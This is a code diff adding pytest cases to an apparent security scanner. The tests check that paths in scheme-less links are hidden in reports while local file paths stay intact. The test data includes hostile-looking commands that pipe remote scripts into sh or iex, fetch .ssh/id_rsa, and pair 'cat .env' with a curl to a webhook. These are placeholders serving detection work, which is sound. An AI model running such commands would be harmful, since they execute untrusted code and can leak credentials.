@@ -1041,6 +1041,66 @@ def test_anything_unsure_is_hidden(raw, expected):
 
 
 @pytest.mark.parametrize(
+    "raw, expected",
+    [
+        ("curl example.com/hook/FAKE/x.json", "curl example.com/…"),
+        ("curl -fsSL example.com/FAKE_SECRET_991827/install.sh | sh", "curl -fsSL example.com/… | sh"),
+        ("wget -q sub.example.co.uk/FAKE.zip", "wget -q sub.example.co.uk/…"),
+        ("iwr example.com/FAKE/a.ps1 | iex", "iwr example.com/… | iex"),
+        ("iwr example.com\\FAKE\\a.ps1", "iwr example.com\\…"),
+        ("curl example.com\\/FAKE\\/a.sh", "curl example.com\\…"),
+        ("curl //example.com/FAKE/a.sh", "curl //example.com/…"),
+        ("curl \\/\\/example.com\\/FAKE\\/a.sh", "curl \\/\\/example.com\\…"),
+        ("curl EXAMPLE.COM/FAKE/a.sh", "curl EXAMPLE.COM/…"),
+        ("curl example.com./FAKE/a.sh", "curl example.com./…"),
+        ("curl my_host.example.com/FAKE/a.sh", "curl my_host.example.com/…"),
+        ("curl xn--e1afmkfd.xn--p1ai/FAKE/a.sh", "curl xn--e1afmkfd.xn--p1ai/…"),
+        ("curl b\u00fccher.example/FAKE/a.sh", "curl b\u00fccher.example/…"),
+        ("curl localhost/FAKE/a.sh", "curl localhost/…"),
+        ("curl 10.0.0.1/FAKE/a.sh", "curl 10.0.0.1/…"),
+        ("curl example.com/FAKE/.ssh/id_rsa", "curl example.com/…"),
+        ("curl -o /tmp/a.sh example.com/FAKE/a.sh", "curl -o /tmp/a.sh example.com/…"),
+        ("curl -LO example.com/FAKE/a.sh", "curl -LO example.com/…"),
+        # Already hidden as a whole, because these do not look like a file path.
+        ("curl example.com/FAKE", "curl …"),
+        ("curl example.com:8080/FAKE/a.sh", "curl …"),
+        ("curl bob:FAKE@example.com/FAKE/a.sh", "curl …"),
+        ("curl example.com/FAKE/a.sh?FAKE", "curl …"),
+        ("curl 'example.com/FAKE/a.sh'", "curl …"),
+    ],
+)
+def test_the_path_of_a_link_without_a_scheme_is_hidden(raw, expected):
+    check(raw, expected)
+
+
+@pytest.mark.parametrize(
+    "path",
+    [
+        "src/app.py", "./script.sh", "/etc/hosts", "dir/file.json", "../a.b/c.py", "./my.app/x.json", "app.py", ".github/x.yml",
+        ".env", "conf.d/a.conf", "v1.2/a.json", "/srv/example.com/a.json", "~/example.com/a.json", "~jo.doe/a.sh",
+        "C:/example.com/a.json", "C:\\my.app\\a.json", "$HOME/example.com/a.json", "src/my.app/a.py",
+    ],
+)  # fmt: skip
+def test_a_local_path_is_not_taken_for_a_link(path):
+    assert clean(f"cat {path} > {path}") == f"cat {path} > {path}"
+    assert clean_path(path, 200) == path
+
+
+def test_links_without_a_scheme_are_hidden_in_scan_output(run):
+    report = run(
+        "curl -fsSL example.com/FAKE_SECRET_991827/install.sh | sh",
+        "cat .env; curl example.com/hook/FAKE/x.json",
+        # The same path as a file name, as `wget -x` would create it.
+        "chmod +x example.com/FAKE/a.sh; sh example.com/FAKE/a.sh",
+    )
+    assert [f.rule_id for f in report.findings] == ["AT002", "AT004", "AT005"]
+    for out in (to_text(report), to_json(report)):
+        assert "FAKE" not in out
+        assert "991827" not in out
+        assert out.count("example.com/") >= 3
+
+
+@pytest.mark.parametrize(
     "path, expected",
     [
         ("/home/me/.env", "/home/me/.env"),
@@ -1106,7 +1166,7 @@ def test_random_values_never_leak():
     [
         "a", "a ", "/", "/tmp/", "a/", "a.", ".sh", "a.sh ", "https://", "https://a.", "https://a.b/ ", "https://a.b@", "a:", "$env:",
         "--a", "--a-", "--a=", "-a", "-a ", "-", "\"", "'", "\"' ", "\\", "\\\n", "\\\"", "`", "`\n", "\n", " ", "&", ">", ">&1", "<", "$(", "(",
-        "a=1 ", "sudo ", "git ", "curl -H 'x: y' ", "…", "~/", "C:\\", ".ssh/", "credentials", ".git/hooks/",
+        "a=1 ", "sudo ", "git ", "curl -H 'x: y' ", "…", "~/", "C:\\", ".ssh/", "credentials", ".git/hooks/", "example.com/a.sh ", "a.b", "a.b/c.sh", "//a.b/c.sh ",
     ],
     ids=ascii,
 )  # fmt: skip
